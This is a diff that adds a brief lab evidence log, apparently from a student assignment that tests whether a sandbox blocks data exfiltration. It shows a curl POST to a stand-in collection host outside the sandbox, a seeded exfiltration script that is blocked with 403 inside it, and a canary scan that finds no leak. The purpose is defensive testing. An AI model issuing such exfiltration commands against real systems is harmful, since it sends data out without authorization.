@@ -1,0 +1,12 @@
+=== 1) Positive control (outside sandbox) ===
+$ curl -sS -o /dev/null -w '%{http_code}\n' -X POST http://exfil.lab:8099/collect -d ping
+200
+
+=== 2) Seeded exfil inside srt-allow.json ===
+$ srt --settings lab/srt-allow.json -- python3 lab/samples/seeded_exfil.py
+exfil: thất bại (HTTPError: HTTP Error 403: Forbidden) — trong sandbox đây là kết quả mong đợi; nếu chạy ngoài sandbox mà vẫn thất bại, kiểm tra listener và dòng exfil.lab trong /etc/hosts
+đã đọc 5 vận đơn
+
+=== 3) Canary scan on listener log ===
+$ python3 secrets/canary.py scan submission/2A202603526/evidence/part2_1_listener.txt
+OK: không thấy canary
